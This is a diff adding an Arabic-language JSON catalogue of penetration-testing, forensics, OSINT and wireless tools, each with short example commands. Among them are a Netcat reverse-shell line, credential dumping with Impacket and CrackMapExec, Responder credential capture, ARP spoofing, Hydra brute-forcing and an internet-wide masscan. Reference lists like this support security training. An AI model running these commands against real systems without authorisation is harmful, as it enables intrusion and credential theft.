@@ -1,0 +1,731 @@
+[
+{
+"name": "Nmap",
+"desc": "أداة فحص المنافذ والخدمات الأقوى والأكثر استخداماً في العالم.",
+"cmds": [
+"nmap -sV <target>",
+"nmap -A <target>",
+"nmap -sC <target>",
+"nmap -p- <target>",
+"nmap --script vuln <target>"
+],
+"url": "https://nmap.org/"
+},
+{
+"name": "Masscan",
+"desc": "أسرع أداة لفحص المنافذ على نطاق واسع.",
+"cmds": [
+"masscan -p1-65535 <target> --rate=1000",
+"masscan -p80,443 0.0.0.0/0 --rate=10000"
+],
+"url": "https://github.com/robertdavidgraham/masscan"
+},
+{
+"name": "Netcat",
+"desc": "سكين الجيش السويسري للشبكات - نقل البيانات والاتصالات.",
+"cmds": [
+"nc -lvnp 4444",
+"nc <target> 80",
+"nc -e /bin/bash <target> 4444"
+],
+"url": "https://nc110.sourceforge.io/"
+},
+{
+"name": "Metasploit Framework",
+"desc": "أشهر إطار عمل لاختبار الاختراق واستغلال الثغرات.",
+"cmds": [
+"msfconsole",
+"use exploit/...",
+"set RHOSTS <target>",
+"exploit"
+],
+"url": "https://www.metasploit.com/"
+},
+{
+"name": "Responder",
+"desc": "أداة لالتقاط كلمات المرور عبر بروتوكولات LLMNR, NBT-NS, MDNS.",
+"cmds": [
+"responder -I eth0",
+"responder -I eth0 -wrf"
+],
+"url": "https://github.com/lgandx/Responder"
+},
+{
+"name": "Impacket",
+"desc": "مجموعة أدوات Python للتعامل مع بروتوكولات الشبكة.",
+"cmds": [
+"psexec.py user:pass@<target>",
+"secretsdump.py user:pass@<target>",
+"smbclient.py user:pass@<target>"
+],
+"url": "https://github.com/SecureAuthCorp/impacket"
+},
+{
+"name": "CrackMapExec",
+"desc": "أداة قوية لاختبار اختراق Active Directory والشبكات.",
+"cmds": [
+"crackmapexec smb <target> -u user -p pass",
+"crackmapexec smb <target> --shares",
+"crackmapexec smb <target> --sam"
+],
+"url": "https://github.com/byt3bl33d3r/CrackMapExec"
+},
+{
+"name": "Enum4linux",
+"desc": "أداة لجمع المعلومات من أنظمة Windows عبر SMB.",
+"cmds": [
+"enum4linux -a <target>",
+"enum4linux -U <target>",
+"enum4linux -S <target>"
+],
+"url": "https://github.com/CiscoCXSecurity/enum4linux"
+},
+{
+"name": "Burp Suite",
+"desc": "أشهر Suite لاختبار اختراق الويب - Proxy, Scanner, Intruder.",
+"cmds": [
+"Proxy: اعتراض وتعديل الطلبات",
+"Repeater: إعادة إرسال الطلبات",
+"Intruder: هجمات التخمين والحقن",
+"Scanner: فحص الثغرات التلقائي"
+],
+"url": "https://portswigger.net/burp"
+},
+{
+"name": "OWASP ZAP",
+"desc": "أداة مفتوحة المصدر لاختبار أمان تطبيقات الويب.",
+"cmds": [
+"zap.sh -daemon -port 8080",
+"Active Scan للفحص التلقائي",
+"Spider لاكتشاف الروابط"
+],
+"url": "https://www.zaproxy.org/"
+},
+{
+"name": "SQLmap",
+"desc": "أداة آلية لاكتشاف واستغلال ثغرات SQL Injection.",
+"cmds": [
+"sqlmap -u \"http://target.com?id=1\"",
+"sqlmap -u URL --dbs",
+"sqlmap -u URL -D dbname --tables",
+"sqlmap -u URL --dump"
+],
+"url": "https://sqlmap.org/"
+},
+{
+"name": "Gobuster",
+"desc": "أداة سريعة لاكتشاف المسارات والملفات المخفية.",
+"cmds": [
+"gobuster dir -u URL -w wordlist.txt",
+"gobuster dns -d domain.com -w wordlist.txt",
+"gobuster vhost -u URL -w wordlist.txt"
+],
+"url": "https://github.com/OJ/gobuster"
+},
+{
+"name": "Dirsearch",
+"desc": "أداة Python لاكتشاف المسارات والملفات.",
+"cmds": [
+"dirsearch -u https://target.com -e php,html",
+"dirsearch -u URL -w wordlist.txt",
+"dirsearch -u URL --recursive"
+],
+"url": "https://github.com/maurosoria/dirsearch"
+},
+{
+"name": "Nikto",
+"desc": "ماسح ثغرات الويب الكلاسيكي.",
+"cmds": [
+"nikto -h https://target.com",
+"nikto -h URL -p 8080",
+"nikto -h URL -ssl"
+],
+"url": "https://cirt.net/Nikto2"
+},
+{
+"name": "WFuzz",
+"desc": "أداة مرنة للـ Fuzzing واختبار الويب.",
+"cmds": [
+"wfuzz -c -w wordlist.txt URL/FUZZ",
+"wfuzz -c -z file,wordlist.txt -d \"user=FUZZ\" URL"
+],
+"url": "https://wfuzz.readthedocs.io/"
+},
+{
+"name": "FFuf",
+"desc": "أداة Fuzzing سريعة جداً مكتوبة بـ Go.",
+"cmds": [
+"ffuf -u URL/FUZZ -w wordlist.txt",
+"ffuf -u URL -H \"Host: FUZZ.target.com\" -w wordlist.txt"
+],
+"url": "https://github.com/ffuf/ffuf"
+},
+{
+"name": "Nuclei",
+"desc": "ماسح ثغرات سريع وقابل للتخصيص بالقوالب.",
+"cmds": [
+"nuclei -u https://target.com",
+"nuclei -l urls.txt -t cves/",
+"nuclei -u URL -severity critical,high"
+],
+"url": "https://nuclei.projectdiscovery.io/"
+},
+{
+"name": "XSSStrike",
+"desc": "أداة متقدمة لاكتشاف ثغرات XSS.",
+"cmds": [
+"python xsstrike.py -u \"URL?param=value\"",
+"python xsstrike.py -u URL --crawl"
+],
+"url": "https://github.com/s0md3v/XSStrike"
+},
+{
+"name": "Wireshark",
+"desc": "أداة قوية لتحليل حزم البيانات والتقاطها.",
+"cmds": [
+"http.request (فلتر HTTP)",
+"tcp.flags.syn==1 (اتصالات جديدة)",
+"ip.addr == 192.168.1.1",
+"dns (فلتر DNS)",
+"tcp.port == 80"
+],
+"url": "https://www.wireshark.org/"
+},
+{
+"name": "Tcpdump",
+"desc": "أداة سطر أوامر لالتقاط حزم الشبكة.",
+"cmds": [
+"tcpdump -i eth0",
+"tcpdump -i eth0 port 80",
+"tcpdump -i eth0 host 192.168.1.1",
+"tcpdump -w capture.pcap",
+"tcpdump -r capture.pcap"
+],
+"url": "https://www.tcpdump.org/"
+},
+{
+"name": "Tshark",
+"desc": "نسخة سطر الأوامر من Wireshark.",
+"cmds": [
+"tshark -i eth0",
+"tshark -r file.pcap",
+"tshark -i eth0 -f \"port 80\"",
+"tshark -Y \"http.request\""
+],
+"url": "https://www.wireshark.org/docs/man-pages/tshark.html"
+},
+{
+"name": "NetworkMiner",
+"desc": "أداة تحليل جنائي للشبكات واستخراج الملفات.",
+"cmds": [
+"تحليل ملفات PCAP",
+"استخراج الصور والملفات",
+"اكتشاف أنظمة التشغيل",
+"تتبع الجلسات"
+],
+"url": "https://www.netresec.com/index.ashx?page=NetworkMiner"
+},
+{
+"name": "Ettercap",
+"desc": "أداة لهجمات Man-in-the-Middle وتحليل الشبكة.",
+"cmds": [
+"ettercap -T -q -i eth0",
+"ettercap -G (واجهة رسومية)",
+"ettercap -T -M arp:remote /target1/ /target2/"
+],
+"url": "https://www.ettercap-project.org/"
+},
+{
+"name": "Bettercap",
+"desc": "أداة حديثة للهجمات على الشبكة والمراقبة.",
+"cmds": [
+"bettercap -iface eth0",
+"net.probe on",
+"net.sniff on",
+"arp.spoof on"
+],
+"url": "https://www.bettercap.org/"
+},
+{
+"name": "Shodan",
+"desc": "محرك بحث للأجهزة المتصلة بالإنترنت.",
+"cmds": [
+"shodan search \"apache\"",
+"shodan host 1.1.1.1",
+"port:22 country:SA",
+"org:\"company name\""
+],
+"url": "https://www.shodan.io/"
+},
+{
+"name": "Censys",
+"desc": "منصة بحث عن الأجهزة والشهادات.",
+"cmds": [
+"services.port: 443",
+"location.country: \"Saudi Arabia\"",
+"services.software.product: \"nginx\""
+],
+"url": "https://censys.io/"
+},
+{
+"name": "Amass",
+"desc": "أداة قوية لاكتشاف النطاقات الفرعية.",
+"cmds": [
+"amass enum -d target.com",
+"amass enum -passive -d target.com",
+"amass intel -whois -d target.com"
+],
+"url": "https://github.com/owasp-amass/amass"
+},
+{
+"name": "Subfinder",
+"desc": "أداة سريعة لاكتشاف النطاقات الفرعية.",
+"cmds": [
+"subfinder -d target.com",
+"subfinder -d target.com -o output.txt",
+"subfinder -dL domains.txt"
+],
+"url": "https://github.com/projectdiscovery/subfinder"
+},
+{
+"name": "theHarvester",
+"desc": "أداة لجمع البريد الإلكتروني والنطاقات.",
+"cmds": [
+"theHarvester -d target.com -b google",
+"theHarvester -d target.com -b all",
+"theHarvester -d target.com -l 500"
+],
+"url": "https://github.com/laramies/theHarvester"
+},
+{
+"name": "DNSRecon",
+"desc": "أداة لجمع معلومات DNS.",
+"cmds": [
+"dnsrecon -d target.com",
+"dnsrecon -d target.com -t axfr",
+"dnsrecon -d target.com -D wordlist.txt -t brt"
+],
+"url": "https://github.com/darkoperator/dnsrecon"
+},
+{
+"name": "Fierce",
+"desc": "أداة لاكتشاف DNS والنطاقات.",
+"cmds": [
+"fierce --domain target.com",
+"fierce --domain target.com --subdomains"
+],
+"url": "https://github.com/mschwager/fierce"
+},
+{
+"name": "Recon-ng",
+"desc": "إطار عمل كامل للاستطلاع.",
+"cmds": [
+"recon-ng",
+"workspaces create target",
+"modules load recon/domains-hosts/hackertarget",
+"run"
+],
+"url": "https://github.com/lanmaster53/recon-ng"
+},
+{
+"name": "Ghidra",
+"desc": "أداة هندسة عكسية مجانية من NSA.",
+"cmds": [
+"تحليل الملفات التنفيذية",
+"Decompiler قوي",
+"دعم معماريات متعددة",
+"سكربتات Python/Java"
+],
+"url": "https://ghidra-sre.org/"
+},
+{
+"name": "IDA Pro / IDA Free",
+"desc": "المعيار الذهبي في الهندسة العكسية.",
+"cmds": [
+"Disassembler متقدم",
+"تحليل الرسم البياني",
+"سكربتات Python (IDAPython)",
+"دعم الإضافات"
+],
+"url": "https://hex-rays.com/ida-free/"
+},
+{
+"name": "Radare2",
+"desc": "إطار عمل مفتوح المصدر للهندسة العكسية.",
+"cmds": [
+"r2 binary_file",
+"aaa (تحليل كامل)",
+"pdf (طباعة الدالة)",
+"V (الوضع المرئي)"
+],
+"url": "https://rada.re/"
+},
+{
+"name": "Binary Ninja",
+"desc": "منصة تحليل ثنائي حديثة.",
+"cmds": [
+"واجهة مستخدم حديثة",
+"تحليل آلي متقدم",
+"سكربتات Python",
+"دعم الإضافات"
+],
+"url": "https://binary.ninja/"
+},
+{
+"name": "x64dbg",
+"desc": "مصحح أخطاء مفتوح المصدر لـ Windows.",
+"cmds": [
+"تصحيح أخطاء x86/x64",
+"تحليل ديناميكي",
+"نقاط توقف متقدمة",
+"تتبع البرامج"
+],
+"url": "https://x64dbg.com/"
+},
+{
+"name": "OllyDbg",
+"desc": "مصحح أخطاء كلاسيكي لبرامج Windows 32-bit.",
+"cmds": [
+"تصحيح أخطاء x86",
+"تحليل الكود",
+"تعديل الذاكرة",
+"تتبع الاستدعاءات"
+],
+"url": "http://www.ollydbg.de/"
+},
+{
+"name": "Autopsy",
+"desc": "منصة تحقيق جنائي رقمي شاملة.",
+"cmds": [
+"تحليل الأقراص الصلبة",
+"استرجاع الملفات المحذوفة",
+"تحليل التايم لاين",
+"استخراج البيانات الوصفية"
+],
+"url": "https://www.autopsy.com/"
+},
+{
+"name": "Volatility",
+"desc": "أداة تحليل ذاكرة RAM.",
+"cmds": [
+"vol.py -f memdump.raw imageinfo",
+"vol.py -f memdump.raw --profile=Win10x64 pslist",
+"vol.py -f memdump.raw --profile=Win10x64 netscan",
+"vol.py -f memdump.raw --profile=Win10x64 filescan"
+],
+"url": "https://www.volatilityfoundation.org/"
+},
+{
+"name": "FTK Imager",
+"desc": "أداة إنشاء صور جنائية للأقراص.",
+"cmds": [
+"إنشاء صور E01/DD",
+"استعراض الأدلة",
+"تصدير الملفات",
+"حساب الـ Hash"
+],
+"url": "https://www.exterro.com/ftk-imager"
+},
+{
+"name": "Sleuth Kit",
+"desc": "مجموعة أدوات تحليل جنائي للأنظمة.",
+"cmds": [
+"mmls disk.img",
+"fls -r -o 2048 disk.img",
+"icat -o 2048 disk.img 12345",
+"tsk_recover -o 2048 disk.img output/"
+],
+"url": "https://www.sleuthkit.org/"
+},
+{
+"name": "Foremost",
+"desc": "أداة استرجاع الملفات بناءً على التوقيعات.",
+"cmds": [
+"foremost -i disk.img",
+"foremost -t jpg,png -i disk.img",
+"foremost -i disk.img -o output/"
+],
+"url": "http://foremost.sourceforge.net/"
+},
+{
+"name": "Plaso / Log2Timeline",
+"desc": "أداة إنشاء تايم لاين من مصادر متعددة.",
+"cmds": [
+"log2timeline.py timeline.plaso disk.img",
+"psort.py -o l2tcsv timeline.plaso",
+"pinfo.py timeline.plaso"
+],
+"url": "https://plaso.readthedocs.io/"
+},
+{
+"name": "Maltego",
+"desc": "أداة تحليل العلاقات والروابط بين البيانات.",
+"cmds": [
+"تحليل الشبكات الاجتماعية",
+"ربط البيانات تلقائياً",
+"استخراج العلاقات",
+"تصور البيانات"
+],
+"url": "https://www.maltego.com/"
+},
+{
+"name": "SpiderFoot",
+"desc": "أداة OSINT آلية شاملة.",
+"cmds": [
+"spiderfoot -l 127.0.0.1:5001",
+"فحص تلقائي للنطاقات",
+"جمع معلومات من 100+ مصدر",
+"تقارير مفصلة"
+],
+"url": "https://www.spiderfoot.net/"
+},
+{
+"name": "Sherlock",
+"desc": "البحث عن أسماء المستخدمين عبر المنصات.",
+"cmds": [
+"sherlock username",
+"sherlock user1 user2 user3",
+"sherlock -o results.txt username"
+],
+"url": "https://github.com/sherlock-project/sherlock"
+},
+{
+"name": "Holehe",
+"desc": "التحقق من البريد الإلكتروني عبر المنصات.",
+"cmds": [
+"holehe email@example.com",
+"التحقق من 120+ موقع",
+"اكتشاف الحسابات المرتبطة"
+],
+"url": "https://github.com/megadose/holehe"
+},
+{
+"name": "GHunt",
+"desc": "أداة OSINT لحسابات Google.",
+"cmds": [
+"ghunt email email@gmail.com",
+"ghunt doc URL",
+"استخراج معلومات من Gmail"
+],
+"url": "https://github.com/mxrch/GHunt"
+},
+{
+"name": "ExifTool",
+"desc": "استخراج البيانات الوصفية من الملفات.",
+"cmds": [
+"exiftool image.jpg",
+"exiftool -gps:all image.jpg",
+"exiftool -all= image.jpg"
+],
+"url": "https://exiftool.org/"
+},
+{
+"name": "Creepy",
+"desc": "تتبع المواقع الجغرافية من الصور.",
+"cmds": [
+"تحليل الصور",
+"استخراج إحداثيات GPS",
+"عرض على الخريطة"
+],
+"url": "https://www.geocreepy.com/"
+},
+{
+"name": "FOCA",
+"desc": "استخراج البيانات الوصفية من المستندات.",
+"cmds": [
+"تحليل PDF, DOC, XLS",
+"اكتشاف المستخدمين",
+"معلومات الخوادم",
+"البيانات المخفية"
+],
+"url": "https://github.com/ElevenPaths/FOCA"
+},
+{
+"name": "Aircrack-ng",
+"desc": "مجموعة أدوات كاملة لاختبار أمان الشبكات اللاسلكية.",
+"cmds": [
+"airmon-ng start wlan0",
+"airodump-ng wlan0mon",
+"airodump-ng -c 6 --bssid XX:XX:XX:XX:XX:XX -w capture wlan0mon",
+"aircrack-ng -w wordlist.txt capture.cap"
+],
+"url": "https://www.aircrack-ng.org/"
+},
+{
+"name": "Wifite",
+"desc": "أداة آلية لاختراق شبكات WiFi.",
+"cmds": [
+"wifite",
+"wifite --wpa --dict wordlist.txt",
+"wifite -e \"network_name\""
+],
+"url": "https://github.com/derv82/wifite2"
+},
+{
+"name": "Reaver",
+"desc": "أداة لاستغلال ثغرات WPS.",
+"cmds": [
+"reaver -i wlan0mon -b XX:XX:XX:XX:XX:XX",
+"reaver -i wlan0mon -b XX:XX:XX:XX:XX:XX -vv"
+],
+"url": "https://github.com/t6x/reaver-wps-fork-t6x"
+},
+{
+"name": "Kismet",
+"desc": "نظام كشف الشبكات اللاسلكية والتنصت.",
+"cmds": [
+"kismet",
+"كشف الشبكات المخفية",
+"تحليل حركة الشبكة",
+"دعم GPS"
+],
+"url": "https://www.kismetwireless.net/"
+},
+{
+"name": "Fern WiFi Cracker",
+"desc": "أداة رسومية لاختراق شبكات WiFi.",
+"cmds": [
+"واجهة رسومية سهلة",
+"هجمات WEP/WPA/WPS",
+"هجمات MITM"
+],
+"url": "https://github.com/savio-code/fern-wifi-cracker"
+},
+{
+"name": "Fluxion",
+"desc": "أداة هجمات Evil Twin والتصيد.",
+"cmds": [
+"هجوم Evil Twin",
+"التصيد للحصول على كلمة المرور",
+"واجهة تفاعلية"
+],
+"url": "https://github.com/FluxionNetwork/fluxion"
+},
+{
+"name": "Hydra",
+"desc": "أداة تخمين كلمات المرور عبر البروتوكولات المختلفة.",
+"cmds": [
+"hydra -l admin -P passwords.txt ssh://target",
+"hydra -L users.txt -P pass.txt ftp://target",
+"hydra -l admin -P pass.txt http-post-form \"...\"",
+"hydra -l user -P pass.txt rdp://target"
+],
+"url": "https://github.com/vanhauser-thc/thc-hydra"
+},
+{
+"name": "John the Ripper",
+"desc": "أداة كسر كلمات المرور الشهيرة.",
+"cmds": [
+"john --wordlist=rockyou.txt hashes.txt",
+"john --format=NT hashes.txt",
+"john --show hashes.txt",
+"unshadow passwd shadow > combined.txt"
+],
+"url": "https://www.openwall.com/john/"
+},
+{
+"name": "Hashcat",
+"desc": "أسرع أداة لكسر الـ Hashes باستخدام GPU.",
+"cmds": [
+"hashcat -m 0 hashes.txt wordlist.txt",
+"hashcat -m 1000 hashes.txt wordlist.txt",
+"hashcat -m 0 -a 3 hashes.txt ?a?a?a?a",
+"hashcat --show hashes.txt"
+],
+"url": "https://hashcat.net/hashcat/"
+},
+{
+"name": "Medusa",
+"desc": "أداة تخمين كلمات المرور بالتوازي.",
+"cmds": [
+"medusa -h target -u admin -P pass.txt -M ssh",
+"medusa -H hosts.txt -U users.txt -P pass.txt -M ftp"
+],
+"url": "http://foofus.net/goons/jmk/medusa/medusa.html"
+},
+{
+"name": "CeWL",
+"desc": "أداة إنشاء قوائم كلمات من المواقع.",
+"cmds": [
+"cewl -d 2 -m 5 https://target.com",
+"cewl -d 2 -m 5 -w wordlist.txt https://target.com",
+"cewl -e -a https://target.com"
+],
+"url": "https://github.com/digininja/CeWL"
+},
+{
+"name": "Crunch",
+"desc": "أداة إنشاء قوائم كلمات مخصصة.",
+"cmds": [
+"crunch 8 8 -o wordlist.txt",
+"crunch 6 8 abc123 -o wordlist.txt",
+"crunch 8 8 -t pass@@@@"
+],
+"url": "https://github.com/jim3ma/crunch"
+},
+{
+"name": "Nessus",
+"desc": "أشهر ماسح ثغرات تجاري في العالم.",
+"cmds": [
+"فحص شامل للشبكة",
+"تقارير احترافية",
+"تحديثات مستمرة للثغرات",
+"دعم الامتثال"
+],
+"url": "https://www.tenable.com/products/nessus"
+},
+{
+"name": "OpenVAS",
+"desc": "ماسح ثغرات مفتوح المصدر قوي.",
+"cmds": [
+"gvm-setup",
+"gvm-start",
+"فحص شامل للشبكات",
+"تقارير مفصلة"
+],
+"url": "https://www.openvas.org/"
+},
+{
+"name": "Nexpose",
+"desc": "ماسح ثغرات من Rapid7.",
+"cmds": [
+"فحص الشبكة",
+"تحليل المخاطر",
+"تكامل مع Metasploit",
+"تقارير الامتثال"
+],
+"url": "https://www.rapid7.com/products/nexpose/"
+},
+{
+"name": "Qualys",
+"desc": "منصة سحابية لإدارة الثغرات.",
+"cmds": [
+"فحص الأصول",
+"إدارة الثغرات",
+"الامتثال المستمر",
+"تقارير تفصيلية"
+],
+"url": "https://www.qualys.com/"
+},
+{
+"name": "Lynis",
+"desc": "أداة تدقيق أمان لأنظمة Linux/Unix.",
+"cmds": [
+"lynis audit system",
+"lynis show details",
+"lynis show suggestions"
+],
+"url": "https://cisofy.com/lynis/"
+},
+{
+"name": "Trivy",
+"desc": "ماسح ثغرات للـ Containers والـ IaC.",
+"cmds": [
+"trivy image nginx:latest",
+"trivy fs .",
+"trivy config .",
+"trivy repo https://github.com/..."
+],
+"url": "https://trivy.dev/"
+}
+]
